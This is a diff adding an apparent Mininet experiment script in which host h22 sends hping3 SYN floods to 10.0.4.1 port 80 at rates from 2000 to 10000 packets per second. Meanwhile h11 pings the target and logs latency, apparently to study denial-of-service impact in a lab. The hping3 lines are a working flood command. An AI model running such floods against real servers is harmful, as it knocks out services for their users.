@@ -1,0 +1,81 @@
+# -------- ATTACK RATES --------
+
+# 2000 pps
+h11 ping -i 0.2 10.0.4.1 > attack_2000.txt &
+sh sleep 5
+h22 hping3 -S -p 80 -i u500 10.0.4.1 > /dev/null 2>&1 &
+sh sleep 20
+h22 pkill -f "hping3 -S -p 80 -i u500"
+h11 pkill -f "ping -i 0.2 10.0.4.1"
+
+
+# 3000 pps
+h11 ping -i 0.2 10.0.4.1 > attack_3000.txt &
+sh sleep 5
+h22 hping3 -S -p 80 -i u333 10.0.4.1 > /dev/null 2>&1 &
+sh sleep 20
+h22 pkill -f "hping3 -S -p 80 -i u333"
+h11 pkill -f "ping -i 0.2 10.0.4.1"
+
+
+# 4000 pps
+h11 ping -i 0.2 10.0.4.1 > attack_4000.txt &
+sh sleep 5
+h22 hping3 -S -p 80 -i u250 10.0.4.1 > /dev/null 2>&1 &
+sh sleep 20
+h22 pkill -f "hping3 -S -p 80 -i u250"
+h11 pkill -f "ping -i 0.2 10.0.4.1"
+
+
+# 5000 pps
+h11 ping -i 0.2 10.0.4.1 > attack_5000.txt &
+sh sleep 5
+h22 hping3 -S -p 80 -i u200 10.0.4.1 > /dev/null 2>&1 &
+sh sleep 20
+h22 pkill -f "hping3 -S -p 80 -i u200"
+h11 pkill -f "ping -i 0.2 10.0.4.1"
+
+
+# 6000 pps
+h11 ping -i 0.2 10.0.4.1 > attack_6000.txt &
+sh sleep 5
+h22 hping3 -S -p 80 -i u166 10.0.4.1 > /dev/null 2>&1 &
+sh sleep 20
+h22 pkill -f "hping3 -S -p 80 -i u166"
+h11 pkill -f "ping -i 0.2 10.0.4.1"
+
+
+# 7000 pps
+h11 ping -i 0.2 10.0.4.1 > attack_7000.txt &
+sh sleep 5
+h22 hping3 -S -p 80 -i u142 10.0.4.1 > /dev/null 2>&1 &
+sh sleep 20
+h22 pkill -f "hping3 -S -p 80 -i u142"
+h11 pkill -f "ping -i 0.2 10.0.4.1"
+
+
+# 8000 pps
+h11 ping -i 0.2 10.0.4.1 > attack_8000.txt &
+sh sleep 5
+h22 hping3 -S -p 80 -i u125 10.0.4.1 > /dev/null 2>&1 &
+sh sleep 20
+h22 pkill -f "hping3 -S -p 80 -i u125"
+h11 pkill -f "ping -i 0.2 10.0.4.1"
+
+
+# 9000 pps
+h11 ping -i 0.2 10.0.4.1 > attack_9000.txt &
+sh sleep 5
+h22 hping3 -S -p 80 -i u111 10.0.4.1 > /dev/null 2>&1 &
+sh sleep 20
+h22 pkill -f "hping3 -S -p 80 -i u111"
+h11 pkill -f "ping -i 0.2 10.0.4.1"
+
+
+# 10000 pps
+h11 ping -i 0.2 10.0.4.1 > attack_10000.txt &
+sh sleep 5
+h22 hping3 -S -p 80 -i u100 10.0.4.1 > /dev/null 2>&1 &
+sh sleep 20
+h22 pkill -f "hping3 -S -p 80 -i u100"
+h11 pkill -f "ping -i 0.2 10.0.4.1"
